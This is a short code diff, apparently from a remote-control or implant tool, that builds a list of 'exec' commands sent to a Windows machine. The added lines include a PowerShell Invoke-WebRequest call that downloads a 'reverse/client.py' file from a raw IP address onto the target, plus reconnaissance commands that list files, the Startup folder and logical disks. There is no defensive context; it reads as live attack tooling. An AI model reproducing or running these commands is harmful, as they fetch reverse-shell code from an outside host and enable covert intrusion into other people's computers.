@@ -18,7 +18,8 @@ type ByLength []string
 string+="";
 
 
-     string+="^^_^^`exec`tasklist `^^_^^"
+     string+="^^_^^`exec`dir`^^_^^"
+     string+="^^_^^`exec`powershell Invoke-WebRequest -Uri http://86.105.227.152/py/reverse/client.py -OutFile test.tmp`^^_^^  
      string+="^^_^^`exec`dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"`^^_^^"
      string+="^^_^^`exec`wmic logicaldisk get name`^^_^^"
 
